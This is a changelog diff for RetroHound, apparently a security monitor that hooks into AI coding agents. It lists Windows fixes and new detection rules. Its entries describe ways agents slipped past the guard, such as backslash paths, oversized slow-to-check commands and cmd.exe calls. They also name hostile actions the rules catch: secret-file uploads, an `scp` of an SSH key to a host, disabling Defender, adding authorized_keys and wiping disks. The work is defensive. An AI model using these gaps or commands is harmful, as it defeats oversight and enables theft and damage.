@@ -8,16 +8,44 @@ and versions follow [Semantic Versioning](https://semver.org/).
 ### Security
 - Windows: the live hook's tamper guard now stops writes to the rules folder and to `~/.retrohound` made with PowerShell or
   cmd (`Set-Content`, `Remove-Item`, `del`, ...) or named with backslashes. Before, a path written with backslashes was
-  never matched there, so an agent could edit the rules or the ignore file unblocked.
+  never matched there, so an agent could edit the rules or the ignore file unblocked. It also sees `curl -o` and `wget -O`
+  into that folder, and no longer blocks reading its files with the errors sent to `/dev/null` or `$null`.
+- `preflight` missed hook commands in a config file saved with a UTF-8 byte order mark, as some Windows editors do, and
+  Codex's Windows-only `commandWindows` hooks. A cloned repo could hide a command either way.
+- Codex: commands run through `cmd.exe` were indexed without their command line, so no rule or guard saw them. A live hook
+  command that Codex sends as plain text on Windows is now read as PowerShell.
+- A very long command built to be slow to check could take the live hook past its 5 second limit, and the call then ran
+  unchecked. The patterns behind it (`secrets_file_upload_command`) are several times faster, and the hook now treats a
+  shell command over 64 KB as a hit (`retrohound_hook_oversize`); files written by heredoc do not count.
 
 ### Added
+- `hook install --agent codex` and `--agent antigravity` work on Windows when Node or RetroHound is in a path with spaces,
+  such as `C:\Program Files\nodejs`. Antigravity needs 8.3 short names on that drive.
+- The Windows locations of the GitHub CLI, gcloud, Terraform, Firefox, Chromium, GnuPG and `_netrc` credential files, and of
+  OpenSSH's `administrators_authorized_keys` and system `ssh_config`, are covered by the rules for those files.
+- `files_config_runs_repo_script`, `control_plane_hook_repo_script` and `control_plane_hook_dropper_script` recognise the
+  Windows ways a hook runs a repo script: backslash paths, `powershell -File`, `cmd /c`, `node.exe`, `%CLAUDE_PROJECT_DIR%`.
 - `secrets_file_upload_command` also covers PowerShell `Invoke-RestMethod` / `Invoke-WebRequest -InFile <secret file>`.
+- `exec_host_protection_disabled` (enforce, high): Microsoft Defender, the Windows firewall, macOS SIP or Gatekeeper,
+  SELinux, `ufw`, auditd and similar switched off, or a Defender exclusion added.
+- Rules now cover the PowerShell way of doing what they already caught in Bash: `Compress-Archive` of a secret folder,
+  `Add-LocalGroupMember Administrators`, `Format-Volume` / `Clear-Disk`, `Add-Content authorized_keys`, a copy into the
+  Startup folder, `Get-ChildItem $HOME -Recurse` for key files, `curl.exe`, and `Remove-Item` / `rmdir /s` / `del /s` of
+  the home folder, a whole drive or a parent folder, whatever the order of path and flags.
 
 ### Fixed
+- Windows: rules missed PowerShell and cmd commands that name a file with backslashes (`scp $HOME\.ssh\id_rsa host:`,
+  `Get-Content $HOME\.codex\auth.json`), because `command_line_unquoted` dropped them as Bash escapes.
 - Codex: a web search that ran several queries was indexed with only the first; all are kept now (`codex/v9`, so the next
   scan re-reads Codex sessions once).
 - Windows: `incident` packs recorded no `rule_set_hash`.
+- Windows: the footprint report missed local-scope MCP servers and read your home folder again as a project; `preflight`
+  skipped every file of a repo at the root of a drive.
+- `secrets_file_upload_command` no longer reports a download from S3, GCS or an rclone remote into a secret file.
 - The test suite passes on Windows, and CI runs it there.
+- `scan` no longer reports lines of current Claude Code (`call-started`, `api-request-route`) and Antigravity's
+  `send_message` as unknown types. None held an action that was missed. A `call-started`
+  line with no matching tool call is still reported.
 
 ### Changed
 - The Homebrew formula and the Velociraptor artifact pin the published 0.3.5 tarball and its SHA-256.
